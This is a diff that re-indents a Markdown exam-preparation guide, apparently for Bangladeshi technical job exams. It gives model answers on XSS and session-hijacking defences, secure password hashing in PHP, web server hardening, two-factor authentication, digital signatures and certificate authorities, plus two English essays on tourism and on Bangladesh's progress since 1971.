+   - Session cookie theft leading to account takeover, keylogging, defacement, redirecting users to phishing sites, and performing actions as the victim.
 
-    (b) Protection methods
+   (b) Protection methods
 
-    - Output encoding — the primary defence. Encode every piece of untrusted data before rendering it, according to its context (HTML body, attribute, JavaScript, URL). `<script>` becomes `&lt;script&gt;` and is displayed rather than executed.
-    - Input validation and sanitisation — whitelist acceptable input; for rich text use a maintained sanitiser such as DOMPurify rather than a hand-written filter.
-    - Content Security Policy (CSP) — an HTTP header restricting which script sources the browser may execute, which neutralises injected inline script.
-    - HttpOnly cookie flag — JavaScript cannot read the session cookie, so even successful XSS cannot steal the session.
-    - Secure and SameSite cookie flags for additional protection.
-    - Avoid dangerous DOM APIs — use `textContent` instead of `innerHTML`; never use `eval()`.
-    - Use a framework with automatic escaping — React, Angular and Vue escape by default.
-    - X-XSS-Protection and X-Content-Type-Options headers as legacy browser hardening.
-    - Regular security testing — SAST, DAST and penetration testing.
-    - Developer training on the rule: never trust input, always encode output.
+   - Output encoding — the primary defence. Encode every piece of untrusted data before rendering it, according to its context (HTML body, attribute, JavaScript, URL). `<script>` becomes `&lt;script&gt;` and is displayed rather than executed.
+   - Input validation and sanitisation — whitelist acceptable input; for rich text use a maintained sanitiser such as DOMPurify rather than a hand-written filter.
+   - Content Security Policy (CSP) — an HTTP header restricting which script sources the browser may execute, which neutralises injected inline script.
+   - HttpOnly cookie flag — JavaScript cannot read the session cookie, so even successful XSS cannot steal the session.
+   - Secure and SameSite cookie flags for additional protection.
+   - Avoid dangerous DOM APIs — use `textContent` instead of `innerHTML`; never use `eval()`.
+   - Use a framework with automatic escaping — React, Angular and Vue escape by default.
+   - X-XSS-Protection and X-Content-Type-Options headers as legacy browser hardening.
+   - Regular security testing — SAST, DAST and penetration testing.
+   - Developer training on the rule: never trust input, always encode output.
 
    XSS কীভাবে কাজ করে
    ![Cross-site scripting: the attacker's script is stored and then executed in other users' browsers](images/xss-attack-gfg.webp)
@@ -4480,98 +4480,98 @@ Answer:
 
 Answer:
 
-    (a) Session hijacking
-    - An attack in which the attacker takes over an already authenticated session by stealing or predicting the session identifier. No password is needed — possessing the session token IS being the user, as far as the server is concerned.
+   (a) Session hijacking
+   - An attack in which the attacker takes over an already authenticated session by stealing or predicting the session identifier. No password is needed — possessing the session token IS being the user, as far as the server is concerned.
 
-    How the session ID is obtained
-    - Packet sniffing on an unencrypted connection.
-    - XSS reading `document.cookie`.
-    - Session fixation — forcing a known session ID on the victim before they log in.
-    - Predictable session IDs generated by a weak algorithm.
-    - Man-in-the-middle interception.
+   How the session ID is obtained
+   - Packet sniffing on an unencrypted connection.
+   - XSS reading `document.cookie`.
+   - Session fixation — forcing a known session ID on the victim before they log in.
+   - Predictable session IDs generated by a weak algorithm.
+   - Man-in-the-middle interception.
 
-    Prevention
-    - HTTPS everywhere, so the cookie can never be sniffed.
-    - HttpOnly, Secure and SameSite cookie flags.
-    - Regenerate the session ID on login (`session_regenerate_id(true)`), which defeats session fixation.
-    - Long, cryptographically random session IDs.
-    - Short idle timeouts and re-authentication for sensitive actions.
-    - Optionally bind the session to the client IP or user agent.
+   Prevention
+   - HTTPS everywhere, so the cookie can never be sniffed.
+   - HttpOnly, Secure and SameSite cookie flags.
+   - Regenerate the session ID on login (`session_regenerate_id(true)`), which defeats session fixation.
+   - Long, cryptographically random session IDs.
+   - Short idle timeouts and re-authentication for sensitive actions.
+   - Optionally bind the session to the client IP or user agent.
 
-    (b) Handling username and password in PHP
+   (b) Handling username and password in PHP
 
-    Passwords must be HASHED, not encrypted. Encryption is reversible; if the database is stolen along with the key, every password is exposed. Hashing is one-way.
+   Passwords must be HASHED, not encrypted. Encryption is reversible; if the database is stolen along with the key, every password is exposed. Hashing is one-way.
 
-    ```php
-    // Registration — hash the password
-    $hash = password_hash($password, PASSWORD_DEFAULT);
-    // PASSWORD_DEFAULT currently uses bcrypt, and includes a random salt automatically
+   ```php
+   // Registration — hash the password
+   $hash = password_hash($password, PASSWORD_DEFAULT);
+   // PASSWORD_DEFAULT currently uses bcrypt, and includes a random salt automatically
 
-    // Store $hash in the database (60+ characters)
+   // Store $hash in the database (60+ characters)
 
-    // Login — verify
-    if (password_verify($enteredPassword, $storedHash)) {
-        session_regenerate_id(true);
-        $_SESSION['user'] = $username;
-        // login successful
-    }
-    ```
+   // Login — verify
+   if (password_verify($enteredPassword, $storedHash)) {
+       session_regenerate_id(true);
+       $_SESSION['user'] = $username;
+       // login successful
+   }
+   ```
 
-    Why `password_hash()` and not `md5()` or `sha1()`
-    - MD5 and SHA-1 are fast, which makes brute-forcing billions of guesses per second feasible on a GPU. They are also broken for collision resistance.
-    - `password_hash()` uses bcrypt (or Argon2), which is deliberately SLOW and includes a random salt per password, so identical passwords produce different hashes and rainbow tables are useless.
+   Why `password_hash()` and not `md5()` or `sha1()`
+   - MD5 and SHA-1 are fast, which makes brute-forcing billions of guesses per second feasible on a GPU. They are also broken for collision resistance.
+   - `password_hash()` uses bcrypt (or Argon2), which is deliberately SLOW and includes a random salt per password, so identical passwords produce different hashes and rainbow tables are useless.
 
-    Protecting the credentials in transit
-    - Always use HTTPS/TLS. Encrypting the password in JavaScript before sending is not a substitute — an attacker who can read the traffic can also read or replace the script.
+   Protecting the credentials in transit
+   - Always use HTTPS/TLS. Encrypting the password in JavaScript before sending is not a substitute — an attacker who can read the traffic can also read or replace the script.
 
 21. **What are the important steps to secure a web server?** *[Bangladesh Bank Assistant Maintenance Engineer 2017 compact it 1228 (ET: N/A)]*
 
 Answer:
 
-    (a) Operating system hardening
-    - Install only what is needed; remove unnecessary packages and services.
-    - Apply security patches promptly — unpatched servers are the most common breach cause.
-    - Disable unused ports and protocols.
-    - Rename or disable default accounts; remove guest accounts.
-    - Enforce a strong password policy and use SSH keys rather than passwords.
+   (a) Operating system hardening
+   - Install only what is needed; remove unnecessary packages and services.
+   - Apply security patches promptly — unpatched servers are the most common breach cause.
+   - Disable unused ports and protocols.
+   - Rename or disable default accounts; remove guest accounts.
+   - Enforce a strong password policy and use SSH keys rather than passwords.
 
-    (b) Web server configuration
-    - Run the web server as a non-privileged user, never as root or Administrator.
-    - Disable directory listing and remove default sample pages and applications.
-    - Hide the version banner (`ServerTokens Prod`, `ServerSignature Off`), so version-specific exploits cannot be targeted easily.
-    - Disable unnecessary modules and HTTP methods (TRACE, PUT, DELETE).
-    - Set correct file and directory permissions; the web root should not be writable by the web server process.
-    - Configure security headers: HSTS, CSP, X-Frame-Options, X-Content-Type-Options.
+   (b) Web server configuration
+   - Run the web server as a non-privileged user, never as root or Administrator.
+   - Disable directory listing and remove default sample pages and applications.
+   - Hide the version banner (`ServerTokens Prod`, `ServerSignature Off`), so version-specific exploits cannot be targeted easily.
+   - Disable unnecessary modules and HTTP methods (TRACE, PUT, DELETE).
+   - Set correct file and directory permissions; the web root should not be writable by the web server process.
+   - Configure security headers: HSTS, CSP, X-Frame-Options, X-Content-Type-Options.
 
-    (c) Encryption
-    - TLS 1.2/1.3 only, with a certificate from a trusted CA.
-    - Disable SSLv3, TLS 1.0 and 1.1, and weak ciphers.
-    - Redirect all HTTP to HTTPS, and enable HSTS.
+   (c) Encryption
+   - TLS 1.2/1.3 only, with a certificate from a trusted CA.
+   - Disable SSLv3, TLS 1.0 and 1.1, and weak ciphers.
+   - Redirect all HTTP to HTTPS, and enable HSTS.
 
-    (d) Network protection
-    - Place the server in a DMZ, never on the internal LAN.
-    - Firewall allowing only ports 80 and 443 inbound.
-    - WAF in front of the application.
-    - DDoS protection and rate limiting.
-    - Restrict administrative access to a management VLAN or through a VPN and bastion host.
+   (d) Network protection
+   - Place the server in a DMZ, never on the internal LAN.
+   - Firewall allowing only ports 80 and 443 inbound.
+   - WAF in front of the application.
+   - DDoS protection and rate limiting.
+   - Restrict administrative access to a management VLAN or through a VPN and bastion host.
 
-    (e) Application security
-    - Secure coding practices, input validation, parameterised queries, output encoding.
-    - Regular VAPT and dependency scanning for vulnerable libraries.
-    - Remove test files, backup files and source control directories (`.git`) from the web root.
+   (e) Application security
+   - Secure coding practices, input validation, parameterised queries, output encoding.
+   - Regular VAPT and dependency scanning for vulnerable libraries.
+   - Remove test files, backup files and source control directories (`.git`) from the web root.
 
-    (f) Access control
-    - Least privilege, role-based access, MFA for administrative logins, and disabling of unused accounts.
+   (f) Access control
+   - Least privilege, role-based access, MFA for administrative logins, and disabling of unused accounts.
 
-    (g) Monitoring, logging and backup
-    - Centralised logging to a SIEM, File Integrity Monitoring on web content, IDS/IPS, and alerting.
-    - Regular backups stored off-server, with tested restores.
-    - Documented incident response plan.
+   (g) Monitoring, logging and backup
+   - Centralised logging to a SIEM, File Integrity Monitoring on web content, IDS/IPS, and alerting.
+   - Regular backups stored off-server, with tested restores.
+   - Documented incident response plan.
 
-    (h) Physical and operational
-    - Secure data centre access, redundant power and cooling, and change management for every configuration change.
+   (h) Physical and operational
+   - Secure data centre access, redundant power and cooling, and change management for every configuration change.
 
-    - Underlying principle: defence in depth plus default deny — remove everything not needed, permit only what is required, and monitor everything that remains.
+   - Underlying principle: defence in depth plus default deny — remove everything not needed, permit only what is required, and monitor everything that remains.
 
 ## Authentication & Access Control (17)
 
@@ -4779,61 +4779,61 @@ Answer: 2FA works by requiring the user to prove identity twice, using two crede
 
 Answer:
 
-    (a) Authentication
-    - The process of verifying that a user, device or system genuinely is who or what it claims to be, before granting access.
-    - It answers the question "Who are you?".
+   (a) Authentication
+   - The process of verifying that a user, device or system genuinely is who or what it claims to be, before granting access.
+   - It answers the question "Who are you?".
 
-    Related but distinct terms
-    - Identification — claiming an identity, such as entering a username.
-    - Authentication — proving that claim, such as entering the password.
-    - Authorisation — deciding what the authenticated user is permitted to do.
-    - Accounting / auditing — recording what they actually did.
+   Related but distinct terms
+   - Identification — claiming an identity, such as entering a username.
+   - Authentication — proving that claim, such as entering the password.
+   - Authorisation — deciding what the authenticated user is permitted to do.
+   - Accounting / auditing — recording what they actually did.
 
-    Authentication methods
-    - Password and PIN, OTP, biometrics, smart cards, digital certificates, security tokens.
+   Authentication methods
+   - Password and PIN, OTP, biometrics, smart cards, digital certificates, security tokens.
 
-    (b) Two-Factor Authentication
-    - Requiring two credentials from two DIFFERENT categories: something you know, something you have, something you are.
-    - The categories must differ — a password plus a security question is not 2FA, since both are knowledge factors.
+   (b) Two-Factor Authentication
+   - Requiring two credentials from two DIFFERENT categories: something you know, something you have, something you are.
+   - The categories must differ — a password plus a security question is not 2FA, since both are knowledge factors.
 
-    Example — internet banking
-    - Factor 1: the customer enters their password (something they know).
-    - Factor 2: the bank sends a 6-digit OTP to the registered mobile, and the customer enters it (something they have).
-    - Access is granted only when both succeed.
+   Example — internet banking
+   - Factor 1: the customer enters their password (something they know).
+   - Factor 2: the bank sends a 6-digit OTP to the registered mobile, and the customer enters it (something they have).
+   - Access is granted only when both succeed.
 
-    Second example — ATM
-    - The card is something you have; the PIN is something you know. This is the oldest and most familiar 2FA in daily life.
+   Second example — ATM
+   - The card is something you have; the PIN is something you know. This is the oldest and most familiar 2FA in daily life.
 
-    Why it matters
-    - Passwords are routinely stolen through phishing, reuse and data breaches. 2FA ensures that a stolen password alone is worthless to the attacker.
+   Why it matters
+   - Passwords are routinely stolen through phishing, reuse and data breaches. 2FA ensures that a stolen password alone is worthless to the attacker.
 
 8. **What do you mean by two factor authentication? Explain with example.** *[BTRC Assistant Director (Technical) 2019 compact it 1147-1148 (ET: N/A)]*
 
 Answer: Two-Factor Authentication means verifying a user's identity using two independent credentials drawn from two DIFFERENT categories of authentication factor, so that compromising one does not grant access.
 
-    The three categories
-    - Something you know — password, PIN, passphrase.
-    - Something you have — mobile phone, hardware token, smart card, security key.
-    - Something you are — fingerprint, face, iris, voice.
+   The three categories
+   - Something you know — password, PIN, passphrase.
+   - Something you have — mobile phone, hardware token, smart card, security key.
+   - Something you are — fingerprint, face, iris, voice.
 
-    Example 1 — mobile banking transfer
-    - The customer opens the app and enters the PIN. *(know)*
-    - The bank sends an OTP to the registered mobile number; the customer enters it. *(have)*
-    - Only then is the transfer executed.
-    - An attacker who phished the PIN cannot complete the transfer without the physical phone.
+   Example 1 — mobile banking transfer
+   - The customer opens the app and enters the PIN. *(know)*
+   - The bank sends an OTP to the registered mobile number; the customer enters it. *(have)*
+   - Only then is the transfer executed.
+   - An attacker who phished the PIN cannot complete the transfer without the physical phone.
 
-    Example 2 — ATM withdrawal
-    - Insert the card *(have)*, enter the PIN *(know)*. A stolen card without the PIN, or a known PIN without the card, is useless.
+   Example 2 — ATM withdrawal
+   - Insert the card *(have)*, enter the PIN *(know)*. A stolen card without the PIN, or a known PIN without the card, is useless.
 
-    Example 3 — corporate email
-    - Password *(know)* plus a code from Microsoft Authenticator *(have)*.
+   Example 3 — corporate email
+   - Password *(know)* plus a code from Microsoft Authenticator *(have)*.
 
-    Why organisations mandate it
-    - Passwords fail constantly through phishing, reuse across sites, and large-scale breaches. 2FA means a leaked password database does not translate into account takeover.
-    - Both PCI DSS and the Bangladesh Bank ICT Security Guideline require MFA for administrative and remote access.
+   Why organisations mandate it
+   - Passwords fail constantly through phishing, reuse across sites, and large-scale breaches. 2FA means a leaked password database does not translate into account takeover.
+   - Both PCI DSS and the Bangladesh Bank ICT Security Guideline require MFA for administrative and remote access.
 
-    Practical caution
-    - SMS OTP is the weakest second factor, being vulnerable to SIM swap and SS7 interception. An authenticator app, push approval, or a FIDO2 hardware key provides substantially stronger protection.
+   Practical caution
+   - SMS OTP is the weakest second factor, being vulnerable to SIM swap and SS7 interception. An authenticator app, push approval, or a FIDO2 hardware key provides substantially stronger protection.
 
 ### Digital Signatures & Certificates (7)
 
@@ -4912,36 +4912,36 @@ Answer:
 
 Answer:
 
-    (a) Digital signature
-    - A cryptographic value attached to an electronic document, created by hashing the document and encrypting that hash with the signer's private key. It proves who signed the document and that it has not been altered.
-    - It provides three guarantees: authentication, integrity and non-repudiation.
+   (a) Digital signature
+   - A cryptographic value attached to an electronic document, created by hashing the document and encrypting that hash with the signer's private key. It proves who signed the document and that it has not been altered.
+   - It provides three guarantees: authentication, integrity and non-repudiation.
 
-    Working
-    - Sign: `Signature = Encrypt(Hash(document), private key)`
-    - Verify: decrypt the signature with the signer's public key, hash the received document independently, and compare the two.
+   Working
+   - Sign: `Signature = Encrypt(Hash(document), private key)`
+   - Verify: decrypt the signature with the signer's public key, hash the received document independently, and compare the two.
 
-    (b) Where it is used
+   (b) Where it is used
 
-    Internet security
-    - SSL/TLS certificates — every HTTPS website relies on digitally signed certificates.
-    - Code signing — Windows, Android and macOS verify the signature of software before installing, so malware cannot masquerade as a legitimate update.
-    - Signed email (S/MIME, PGP).
+   Internet security
+   - SSL/TLS certificates — every HTTPS website relies on digitally signed certificates.
+   - Code signing — Windows, Android and macOS verify the signature of software before installing, so malware cannot masquerade as a legitimate update.
+   - Signed email (S/MIME, PGP).
 
-    Government and legal
-    - e-GP electronic tendering in Bangladesh — bids are digitally signed.
-    - Income tax and VAT return filing.
-    - Digitally signed government circulars and notifications.
-    - Legally valid under the ICT Act 2006, with certificates issued by licensed Certifying Authorities under the CCA.
+   Government and legal
+   - e-GP electronic tendering in Bangladesh — bids are digitally signed.
+   - Income tax and VAT return filing.
+   - Digitally signed government circulars and notifications.
+   - Legally valid under the ICT Act 2006, with certificates issued by licensed Certifying Authorities under the CCA.
 
-    Banking and finance
-    - Payment instructions and fund transfer authorisation.
-    - Inter-bank messaging (SWIFT).
-    - Digitally signed statements and contracts.
+   Banking and finance
+   - Payment instructions and fund transfer authorisation.
+   - Inter-bank messaging (SWIFT).
+   - Digitally signed statements and contracts.
 
-    Other
-    - Blockchain — every cryptocurrency transaction is a digital signature.
-    - E-passports and national ID chips.
-    - Document management systems and digital contracts.
+   Other
+   - Blockchain — every cryptocurrency transaction is a digital signature.
+   - E-passports and national ID chips.
+   - Document management systems and digital contracts.
 
    What signing proves
    ![A digital signature created by hashing the document and encrypting the hash with the signer's private key, and verified with the signer's public key](images/digital-signature-gfg.webp)
@@ -4952,30 +4952,30 @@ Answer:
 
 Answer:
 
-    (a) Digital signature
-    - A mathematical scheme for verifying the authenticity and integrity of a digital message or document. The signer hashes the content and encrypts the hash with their private key; anyone can verify it with the corresponding public key.
+   (a) Digital signature
+   - A mathematical scheme for verifying the authenticity and integrity of a digital message or document. The signer hashes the content and encrypts the hash with their private key; anyone can verify it with the corresponding public key.
 
-    (b) Role in digital security
+   (b) Role in digital security
 
-    1. Authentication
-    - Proves the identity of the sender. Since only the signer holds the private key, a valid signature could only have been produced by them. This prevents impersonation.
+   1. Authentication
+   - Proves the identity of the sender. Since only the signer holds the private key, a valid signature could only have been produced by them. This prevents impersonation.
 
-    2. Integrity
-    - Any modification to the document, however small, produces an entirely different hash. The verification then fails, so tampering is detected with certainty rather than suspicion.
+   2. Integrity
+   - Any modification to the document, however small, produces an entirely different hash. The verification then fails, so tampering is detected with certainty rather than suspicion.
 
-    3. Non-repudiation
-    - The signer cannot later deny having signed, because nobody else possesses that private key. This is what makes digital contracts and payment instructions legally enforceable, and it is a property that no physical measure provides as strongly.
+   3. Non-repudiation
+   - The signer cannot later deny having signed, because nobody else possesses that private key. This is what makes digital contracts and payment instructions legally enforceable, and it is a property that no physical measure provides as strongly.
 
-    4. Trust in an untrusted medium
-    - The internet is an open network where anyone can claim to be anyone. Digital signatures, combined with certificates from a trusted CA, are what allow a browser to be confident it is really talking to the bank.
+   4. Trust in an untrusted medium
+   - The internet is an open network where anyone can claim to be anyone. Digital signatures, combined with certificates from a trusted CA, are what allow a browser to be confident it is really talking to the bank.
 
-    5. Software supply chain protection
-    - Code signing means an operating system will refuse to install an update whose signature does not verify, blocking a major malware distribution route.
+   5. Software supply chain protection
+   - Code signing means an operating system will refuse to install an update whose signature does not verify, blocking a major malware distribution route.
 
-    6. Enabling paperless processes
-    - E-tendering, tax filing, digital contracts and e-governance all depend on it. Without non-repudiation, none of these could replace paper.
+   6. Enabling paperless processes
+   - E-tendering, tax filing, digital contracts and e-governance all depend on it. Without non-repudiation, none of these could replace paper.
 
-    - Limitation worth stating: a digital signature proves who holds the private key, not who was physically at the keyboard. Protecting the private key — in an HSM, smart card or secure enclave — is therefore essential to the whole scheme.
+   - Limitation worth stating: a digital signature proves who holds the private key, not who was physically at the keyboard. Protecting the private key — in an HSM, smart card or secure enclave — is therefore essential to the whole scheme.
 
    Its role in security
    ![The creation and verification of a digital signature using the sender's private and public keys](images/digital-signature-gfg.webp)
@@ -4986,23 +4986,23 @@ Answer:
 
 Answer: A digital signature is an electronic, cryptographic value attached to a document that proves who created it and that it has not been changed since signing.
 
-    How it works
-    - The sender computes a hash of the document, then encrypts that hash with their private key. The result is the signature.
-    - The receiver decrypts the signature with the sender's public key to recover the hash, hashes the received document independently, and compares the two values.
-    - A match confirms both the sender's identity and the document's integrity.
+   How it works
+   - The sender computes a hash of the document, then encrypts that hash with their private key. The result is the signature.
+   - The receiver decrypts the signature with the sender's public key to recover the hash, hashes the received document independently, and compares the two values.
+   - A match confirms both the sender's identity and the document's integrity.
 
-    What it guarantees
-    - Authentication — confirms who signed.
-    - Integrity — confirms nothing was altered.
-    - Non-repudiation — the signer cannot deny signing.
+   What it guarantees
+   - Authentication — confirms who signed.
+   - Integrity — confirms nothing was altered.
+   - Non-repudiation — the signer cannot deny signing.
 
-    Algorithms
-    - RSA, DSA, ECDSA, combined with a hash function such as SHA-256.
+   Algorithms
+   - RSA, DSA, ECDSA, combined with a hash function such as SHA-256.
 
-    Uses
-    - SSL/TLS certificates, signed software updates, e-tendering, tax returns, banking instructions, and blockchain transactions.
+   Uses
+   - SSL/TLS certificates, signed software updates, e-tendering, tax returns, banking instructions, and blockchain transactions.
 
-    - It is legally recognised in Bangladesh under the ICT Act 2006, and it is fundamentally different from a scanned image of a handwritten signature, which can simply be copied onto any document.
+   - It is legally recognised in Bangladesh under the ICT Act 2006, and it is fundamentally different from a scanned image of a handwritten signature, which can simply be copied onto any document.
 
    The signature in short
    ![Digital signature creation and verification using a private and public key pair](images/digital-signature-gfg.webp)
@@ -5013,33 +5013,33 @@ Answer: A digital signature is an electronic, cryptographic value attached to a 
 
 Answer: A Certification Authority (CA) is a trusted third party that issues, manages and revokes digital certificates, binding a public key to a verified identity.
 
-    Purposes of the CA
+   Purposes of the CA
 
-    1. Identity verification
-    - Before issuing a certificate, the CA verifies that the applicant genuinely is the person or organisation they claim to be. This is the foundation of the whole trust model.
+   1. Identity verification
+   - Before issuing a certificate, the CA verifies that the applicant genuinely is the person or organisation they claim to be. This is the foundation of the whole trust model.
 
-    2. Binding a public key to an identity
-    - The core problem in public key cryptography is knowing that a public key really belongs to the claimed owner. Without a CA, an attacker could publish their own key labelled "Bangladesh Bank". The certificate, signed by the CA, is the proof of that binding.
+   2. Binding a public key to an identity
+   - The core problem in public key cryptography is knowing that a public key really belongs to the claimed owner. Without a CA, an attacker could publish their own key labelled "Bangladesh Bank". The certificate, signed by the CA, is the proof of that binding.
 
-    3. Issuing digital certificates
-    - The CA issues an X.509 certificate containing the owner's name, public key, validity period, serial number and the CA's own digital signature.
+   3. Issuing digital certificates
+   - The CA issues an X.509 certificate containing the owner's name, public key, validity period, serial number and the CA's own digital signature.
 
-    4. Signing certificates with its own private key
-    - The CA's signature is what makes the certificate trustworthy. Verifiers already trust the CA's root certificate, which is pre-installed in browsers and operating systems.
+   4. Signing certificates with its own private key
+   - The CA's signature is what makes the certificate trustworthy. Verifiers already trust the CA's root certificate, which is pre-installed in browsers and operating systems.
 
-    5. Maintaining a Certificate Revocation List (CRL) / OCSP
-    - If a private key is compromised or an employee leaves, the certificate must be invalidated before its expiry date. The CA publishes revocation information so verifiers can check current status.
+   5. Maintaining a Certificate Revocation List (CRL) / OCSP
+   - If a private key is compromised or an employee leaves, the certificate must be invalidated before its expiry date. The CA publishes revocation information so verifiers can check current status.
 
-    6. Establishing the chain of trust
-    - Root CA → Intermediate CA → End-entity certificate. A verifier follows this chain up to a root it already trusts.
+   6. Establishing the chain of trust
+   - Root CA → Intermediate CA → End-entity certificate. A verifier follows this chain up to a root it already trusts.
 
-    7. Key lifecycle management
-    - Renewal, re-issuance and archival of certificates.
+   7. Key lifecycle management
+   - Renewal, re-issuance and archival of certificates.
 
-    In Bangladesh
-    - Licensed Certifying Authorities operate under the Controller of Certifying Authorities (CCA), established under the ICT Act 2006. Their certificates give digital signatures legal standing.
+   In Bangladesh
+   - Licensed Certifying Authorities operate under the Controller of Certifying Authorities (CCA), established under the ICT Act 2006. Their certificates give digital signatures legal standing.
 
-    - Without a CA, digital signatures would still prove that the SAME key signed two documents, but not WHOSE key it is — which is precisely what makes a man-in-the-middle attack on unauthenticated key exchange possible.
+   - Without a CA, digital signatures would still prove that the SAME key signed two documents, but not WHOSE key it is — which is precisely what makes a man-in-the-middle attack on unauthenticated key exchange possible.
 
    Why a CA is needed
    ![A digital signature verified using the sender's public key, which a certificate authority vouches for](images/digital-signature-gfg.webp)
@@ -5100,28 +5100,28 @@ Answer: **LDAP — Lightweight Directory Access Protocol.**
 
 Answer: The method used to protect passwords is hashing with a salt — commonly called salted hashing.
 
-    How it works
-    - The password is never stored. Instead, a random value called a salt is generated for each user and appended to the password, and the combination is passed through a one-way hash function.
-    - Only the salt and the resulting hash are stored.
-    - At login, the entered password is combined with the stored salt, hashed the same way, and the two hashes are compared.
+   How it works
+   - The password is never stored. Instead, a random value called a salt is generated for each user and appended to the password, and the combination is passed through a one-way hash function.
+   - Only the salt and the resulting hash are stored.
+   - At login, the entered password is combined with the stored salt, hashed the same way, and the two hashes are compared.
 
-    ```
-    Stored = salt + Hash(password + salt)
-    ```
+   ```
+   Stored = salt + Hash(password + salt)
+   ```
 
-    Why hashing rather than encryption
-    - Hashing is one-way. Even if the entire database is stolen, the original passwords cannot be recovered. Encryption is reversible, so a stolen key would expose every password.
+   Why hashing rather than encryption
+   - Hashing is one-way. Even if the entire database is stolen, the original passwords cannot be recovered. Encryption is reversible, so a stolen key would expose every password.
 
-    Why the salt is essential
-    - Without a salt, two users with the same password produce the same hash, and pre-computed rainbow tables can reverse common passwords instantly.
-    - A unique random salt per user makes every hash different and renders rainbow tables useless.
+   Why the salt is essential
+   - Without a salt, two users with the same password produce the same hash, and pre-computed rainbow tables can reverse common passwords instantly.
+   - A unique random salt per user makes every hash different and renders rainbow tables useless.
 
-    Recommended algorithms
-    - bcrypt, Argon2 and PBKDF2 — deliberately SLOW, which limits an attacker to a few thousand guesses per second instead of billions.
-    - MD5 and SHA-1 must not be used for passwords: they are fast by design, which is exactly the wrong property here.
+   Recommended algorithms
+   - bcrypt, Argon2 and PBKDF2 — deliberately SLOW, which limits an attacker to a few thousand guesses per second instead of billions.
+   - MD5 and SHA-1 must not be used for passwords: they are fast by design, which is exactly the wrong property here.
 
-    Supporting measures
-    - Strong password policy, account lockout after failed attempts, multi-factor authentication, and never transmitting passwords except over TLS.
+   Supporting measures
+   - Strong password policy, account lockout after failed attempts, multi-factor authentication, and never transmitting passwords except over TLS.
 
 ## Cryptography & Network Security (14)
 
@@ -5131,47 +5131,47 @@ Answer: The method used to protect passwords is hashing with a salt — commonly
 
 Answer: (This is an English paragraph question that appears inside the network-security paper.)
 
-    **Tourism Development in Bangladesh**
+   **Tourism Development in Bangladesh**
 
-    Bangladesh holds immense potential for tourism, yet the sector still contributes only a small share of national income. The country's natural and cultural assets are exceptional. **Cox's Bazar** offers the world's longest unbroken natural sea beach, some 120 kilometres of it. The **Sundarbans**, the largest mangrove forest on earth and a UNESCO World Heritage Site, is the only home of the Royal Bengal Tiger. The hill districts of **Bandarban, Rangamati and Khagrachhari**, along with **Sajek Valley**, offer forested hills and lakes, while **Saint Martin's**, the country's only coral island, draws visitors from across the region. The archaeological sites at **Paharpur** (Somapura Mahavihara) and the ruined mosque city of **Bagerhat** are also World Heritage Sites, and **Mahasthangarh** preserves the country's oldest urban remains.
+   Bangladesh holds immense potential for tourism, yet the sector still contributes only a small share of national income. The country's natural and cultural assets are exceptional. **Cox's Bazar** offers the world's longest unbroken natural sea beach, some 120 kilometres of it. The **Sundarbans**, the largest mangrove forest on earth and a UNESCO World Heritage Site, is the only home of the Royal Bengal Tiger. The hill districts of **Bandarban, Rangamati and Khagrachhari**, along with **Sajek Valley**, offer forested hills and lakes, while **Saint Martin's**, the country's only coral island, draws visitors from across the region. The archaeological sites at **Paharpur** (Somapura Mahavihara) and the ruined mosque city of **Bagerhat** are also World Heritage Sites, and **Mahasthangarh** preserves the country's oldest urban remains.
 
-    Realising this potential requires deliberate development. **Connectivity** must improve: better roads, rail links and regional air services to the tourist districts. **Accommodation** needs modern, eco-friendly hotels and resorts at a range of prices, and the sites themselves need clean toilets, safe drinking water and proper waste management. **Digital facilities** — online booking, digital payment and reliable information in English — make the country accessible to foreign visitors, as does a simplified and faster visa process. **Safety and security** for visitors, especially women travellers, must be visible and dependable.
+   Realising this potential requires deliberate development. **Connectivity** must improve: better roads, rail links and regional air services to the tourist districts. **Accommodation** needs modern, eco-friendly hotels and resorts at a range of prices, and the sites themselves need clean toilets, safe drinking water and proper waste management. **Digital facilities** — online booking, digital payment and reliable information in English — make the country accessible to foreign visitors, as does a simplified and faster visa process. **Safety and security** for visitors, especially women travellers, must be visible and dependable.
 
-    Equally important is **sustainability**. Uncontrolled construction at Cox's Bazar and pressure on the Sundarbans show how quickly tourism can destroy the very asset it sells. **Community-based eco-tourism**, in which local people own and run the services and keep the income, protects both the environment and the livelihood. With **trained guides**, professional hospitality education and an active international marketing campaign, tourism can become a significant source of foreign exchange and, above all, of employment for young people in regions that have few other industries.
+   Equally important is **sustainability**. Uncontrolled construction at Cox's Bazar and pressure on the Sundarbans show how quickly tourism can destroy the very asset it sells. **Community-based eco-tourism**, in which local people own and run the services and keep the income, protects both the environment and the livelihood. With **trained guides**, professional hospitality education and an active international marketing campaign, tourism can become a significant source of foreign exchange and, above all, of employment for young people in regions that have few other industries.
 
 2. **English: “50 years of bangladesh achievement and progress”** *[National Skills Development Authority – NSDA Post: Programmer; Date: 10 March, 2024 Exam Taker: NSDA; Total:90 GK:60, T:30 [bitbox it book 376]]*
 
 Answer: (This is an English essay question that appears inside the network-security paper.)
 
-    **Fifty Years of Bangladesh: Achievement and Progress**
+   **Fifty Years of Bangladesh: Achievement and Progress**
 
-    Bangladesh became independent in **1971**, in a country devastated by war, flood and famine, with little industry and a population most observers expected it could not feed. Fifty years later the picture is very different, and the change is best seen area by area.
+   Bangladesh became independent in **1971**, in a country devastated by war, flood and famine, with little industry and a population most observers expected it could not feed. Fifty years later the picture is very different, and the change is best seen area by area.
 
-    **Economy.** Bangladesh moved from one of the poorest countries in the world to a **lower-middle-income** economy, with sustained growth of around 6–7 percent for most of the 2010s. It met the United Nations criteria for **graduation from Least Developed Country status**. Two pillars carried this: the **ready-made garment industry**, which made Bangladesh the world's second-largest apparel exporter and employs about four million workers, most of them women, and **remittances** from migrant workers abroad.
+   **Economy.** Bangladesh moved from one of the poorest countries in the world to a **lower-middle-income** economy, with sustained growth of around 6–7 percent for most of the 2010s. It met the United Nations criteria for **graduation from Least Developed Country status**. Two pillars carried this: the **ready-made garment industry**, which made Bangladesh the world's second-largest apparel exporter and employs about four million workers, most of them women, and **remittances** from migrant workers abroad.
 
-    **Food and agriculture.** Rice production roughly tripled, and the country reached **food self-sufficiency in rice** — the single achievement that most confounded the predictions of 1971. Bangladesh is also among the world's leading producers of inland fish and vegetables.
+   **Food and agriculture.** Rice production roughly tripled, and the country reached **food self-sufficiency in rice** — the single achievement that most confounded the predictions of 1971. Bangladesh is also among the world's leading producers of inland fish and vegetables.
 
